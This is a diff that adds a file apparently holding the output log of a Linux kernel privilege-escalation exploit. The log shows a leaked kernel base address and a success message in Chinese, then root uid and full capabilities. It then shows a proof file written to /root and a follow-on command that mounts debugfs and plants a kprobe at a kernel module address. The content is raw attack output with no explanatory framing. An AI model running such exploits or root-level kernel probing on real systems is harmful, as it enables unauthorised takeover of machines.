@@ -1,0 +1,17 @@
+[*] BASE=0xffffffff81000000
+[+] 第 1 次提权成功
+[+] back in userspace: uid=0 euid=0
+[+] /root/lpe_proof written, uid=0 in init userns
+uid=0(root) gid=0(root) groups=0(root)
+Uid:	0	0	0	0
+CapEff:	000001ffffffffff
+CapBnd:	000001ffffffffff
+NoNewPrivs:	0
+[*] CMD: mount -t debugfs none /sys/kernel/debug 2>/dev/null; ls /sys/kernel/debug/tracing/ 2>/dev/null | head -4; echo "--kprobe:"; echo "p:kb _text+0 a=@0xffffffffc023a000:x64" > /sys/kernel/debug/tracing/kprobe_events 2>&1 | head -2; echo "--err:$?"; grep -c kb /sys/kernel/debug/tracing/kprobe_events 2>/dev/null
+available_events
+available_filter_functions
+available_filter_functions_addrs
+available_tracers
+--kprobe:
+--err:0
+0
